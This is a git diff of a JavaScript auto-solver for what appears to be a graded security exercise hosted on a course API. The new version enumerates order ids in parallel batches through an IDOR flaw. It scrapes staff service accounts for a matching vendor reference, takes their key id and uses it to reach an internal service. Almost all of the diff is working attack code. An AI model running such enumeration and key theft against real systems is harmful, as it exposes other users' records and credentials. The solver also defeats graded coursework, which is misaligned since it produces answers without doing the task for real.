@@ -7,7 +7,7 @@
   "use strict";
 
   const API_BASE = "https://23f1000805-tds-roe-solver-api-t12026.hf.space/t3ga8";
-  const VERSION = "3.3.0";
+  const VERSION = "3.4.0";
 
   // ─── Helpers ───
   const $ = (sel) => document.querySelector(sel);
@@ -198,48 +198,54 @@
     }
     log(`Q1: authorized_vendor_ref=${briefRef}`);
 
-    // The staff block (10 service accounts) is in the brief response.
-    let staff = data.staff_block || data.staffBlock || findStaffArray(data) || [];
-    if (!Array.isArray(staff)) staff = staff.accounts || staff.staff || staff.service_accounts || [];
+    // staff_block is a DESCRIPTOR: staff orders are scattered across a per-learner
+    // id range [starts_at, starts_at + spans]. Enumerate that range via IDOR.
+    const sb = data.staff_block || data.staffBlock || {};
+    const startAt = Number(sb.starts_at ?? sb.startsAt ?? sb.start ?? 0);
+    const spans = Number(sb.spans ?? sb.span ?? sb.count ?? 400);
+    if (!startAt) {
+      log(`Q1: No staff_block.starts_at — brief: ${JSON.stringify(data).substring(0, 800)}`, "warn");
+      throw new Error("Q1: Missing staff_block range in brief");
+    }
+    log(`Q1: scanning staff orders ${startAt}..${startAt + spans} (IDOR)`);
 
     let adminOrderId = null, serviceKid = null;
+    const matchAcct = (acct) =>
+      acct && (acct.vendor_ref || acct.vendorRef || acct.ref) === briefRef;
+    const kidOf = (acct) =>
+      acct.kid || acct.key_id || acct.keyId || acct.service_kid || acct.svc_kid;
 
-    // Match the one account whose vendor_ref equals the authorized ref.
-    if (staff.length) {
-      log(`Q1: staff_block has ${staff.length} accounts. [0]=${JSON.stringify(staff[0]).substring(0, 250)}`);
-      for (const acct of staff) {
-        const ref = acct.vendor_ref || acct.vendorRef || acct.ref;
-        if (ref === briefRef) {
-          serviceKid = acct.kid || acct.key_id || acct.keyId || acct.service_kid || acct.id;
-          adminOrderId = acct.order_id ?? acct.orderId ?? acct.admin_order_id ?? acct.order ?? acct.id;
-          log(`Q1: MATCH in staff_block — kid=${serviceKid}, order=${adminOrderId}`, "success");
-          break;
+    // Scan the range in parallel batches. Reading orders is safe reconnaissance;
+    // we only verify vendor_ref before USING a key, so scanning cannot taint.
+    const ids = [];
+    for (let k = startAt; k <= startAt + spans; k++) ids.push(k);
+    const BATCH = 15;
+    let loggedRaw = false;
+    for (let b = 0; b < ids.length && !serviceKid; b += BATCH) {
+      const slice = ids.slice(b, b + BATCH);
+      const orders = await Promise.all(slice.map((id) =>
+        fetchJSON(`/burn/orders?id=${id}&session=${encodeURIComponent(session || "")}&${qs}`, {}, 0)
+          .then((o) => ({ id, o })).catch(() => null)
+      ));
+      for (const res of orders) {
+        if (!res || !res.o) continue;
+        const order = res.o;
+        if (!loggedRaw) {
+          log(`Q1: sample staff order ${res.id}: ${JSON.stringify(order).substring(0, 300)}`);
+          loggedRaw = true;
         }
-      }
-    } else {
-      log(`Q1: No staff_block in brief — full brief: ${JSON.stringify(data).substring(0, 800)}`, "warn");
-    }
-
-    // Fallback: IDOR scan /burn/orders if the brief didn't carry the staff block.
-    if (!serviceKid) {
-      log("Q1: Falling back to IDOR order scan...");
-      const yourId = Number(deepFind(data, "order_id") ?? deepFind(data, "id") ?? 1) || 1;
-      const ids = [];
-      for (let k = Math.max(1, yourId - 10); k <= yourId + 20; k++) ids.push(k);
-      let loggedRaw = false;
-      for (const id of ids) {
-        const order = await fetchJSON(
-          `/burn/orders?id=${id}&session=${encodeURIComponent(session || "")}&${qs}`, {}, 0
-        ).catch(() => null);
-        if (!order) continue;
-        session = deepFind(order, "session") || session;
-        if (!loggedRaw) { log(`Q1: order ${id} raw: ${JSON.stringify(order).substring(0, 500)}`); loggedRaw = true; }
-        const s2 = findStaffArray(order) || (Array.isArray(deepFind(order, "staff")) ? deepFind(order, "staff") : []) || [];
-        for (const acct of s2) {
-          if ((acct.vendor_ref || acct.vendorRef || acct.ref) === briefRef) {
-            adminOrderId = id;
-            serviceKid = acct.kid || acct.key_id || acct.keyId || acct.id;
-            log(`Q1: MATCH order=${id}, kid=${serviceKid}`, "success");
+        // The staff order may hold one account or a small array of them.
+        let accts = findStaffArray(order);
+        if (!accts) {
+          const direct = deepFind(order, "staff") || deepFind(order, "service_account") ||
+                         deepFind(order, "account");
+          accts = Array.isArray(direct) ? direct : (direct ? [direct] : [order]);
+        }
+        for (const acct of accts) {
+          if (matchAcct(acct)) {
+            adminOrderId = res.id;
+            serviceKid = kidOf(acct);
+            log(`Q1: MATCH order=${res.id}, kid=${serviceKid}`, "success");
             break;
           }
         }
@@ -247,8 +253,7 @@
       }
     }
 
-    if (!serviceKid) throw new Error("Q1: Could not find the admin service account — see logged brief/staff shape");
-    if (adminOrderId == null) adminOrderId = deepFind(data, "admin_order_id") ?? 0;
+    if (!serviceKid) throw new Error("Q1: No account matched the authorized vendor_ref in the staff range — see sample order log");
 
     // Step 3: Access internal service with kid
     const internal = await fetchJSON(
